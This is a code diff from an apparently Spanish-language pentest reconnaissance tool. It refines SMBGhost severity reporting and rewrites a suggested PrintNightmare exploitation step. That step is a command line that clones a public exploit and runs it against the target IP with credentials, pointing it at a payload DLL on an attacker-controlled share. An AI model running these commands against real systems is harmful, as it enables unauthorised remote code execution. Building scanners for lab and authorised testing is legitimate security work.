@@ -6231,13 +6231,19 @@ def fp_smb(ip, ports, services, host, deep, base=None):
                 # rango, se baja la severidad y se avisa explícitamente en vez de dar "CVSS 10.0" por
                 # sentado.
                 _wbuild = _detect_win_build(services, host)
-                _ghost_vulnerable_build = _wbuild is None or _wbuild in (18362, 18363)
-                if _ghost_vulnerable_build:
+                if _wbuild in (18362, 18363):
                     _ghost_txt = (
                         "SMB: SMBGhost (CVE-2020-0796, CVSS 10.0 — el máximo posible) — POTENCIALMENTE VULNERABLE "
                         "(dialecto 3.1.1 + compresión activada, comprobado sin credenciales): RCE sin autenticar "
                         "(wormable) o LPE local")
                     res["findings"].append(("critica", _ghost_txt))
+                elif _wbuild is None:
+                    # Dialecto 3.1.1 + compresión lo anuncia cualquier Windows moderno, parcheado o no.
+                    _ghost_txt = (
+                        "SMB: SMBGhost (CVE-2020-0796) — solo se cumple la precondición (dialecto 3.1.1 + compresión, "
+                        "que también anuncian los Windows parcheados) y no se pudo determinar el build: confirma que "
+                        "sea 18362/18363 (Windows 10 y Server 1903/1909) antes de darlo por vulnerable")
+                    res["findings"].append(("media", _ghost_txt))
                 else:
                     _ghost_txt = (
                         f"SMB: SMBGhost (CVE-2020-0796) — dialecto 3.1.1 + compresión activada (precondición del "
@@ -7871,11 +7877,13 @@ def fp_msrpc(ip, ports, services, host, deep):
             # actualizaciones de 2021 en builds parcheadas; sigue siendo habitual en labs/imágenes
             # antiguas tipo HTB/OSCP).
             res["next"].append(
-                "git clone https://github.com/cube0x0/impacket && cd impacket && python3 ./setup.py "
-                f"install   # PrintNightmare (CVE-2021-34527/CVE-2021-1675) necesita el fork de "
-                f"impacket de cube0x0 (el oficial NO sirve) — luego: python3 CVE-2021-1675.py "
-                f"DOMINIO/USER:PASS@{ip} '\\\\TU_IP\\share\\payload.dll'   # RCE directo si el "
-                "spooler no está parcheado/endurecido")
+                "python3 -m venv pn-venv && pn-venv/bin/pip install git+https://github.com/cube0x0/impacket   "
+                "# PrintNightmare 1/2 (CVE-2021-34527/CVE-2021-1675): necesita el fork de cube0x0 (el oficial "
+                "NO sirve); en un venv para no pisar el impacket del sistema")
+            res["next"].append(
+                "git clone https://github.com/cube0x0/CVE-2021-1675 && pn-venv/bin/python3 "
+                f"CVE-2021-1675/CVE-2021-1675.py DOMINIO/USER:PASS@{ip} '\\\\TU_IP\\share\\payload.dll'   "
+                "# PrintNightmare 2/2, paso MANUAL: RCE directo si el spooler no está parcheado/endurecido")
     elif not rpcdump_confirmed:
         # BUG real (confirmado contra un host real donde rpcdump SÍ corrió y confirmó que no
         # hay coacción): antes esta sugerencia salía siempre que 'coerce' fuera False, aunque
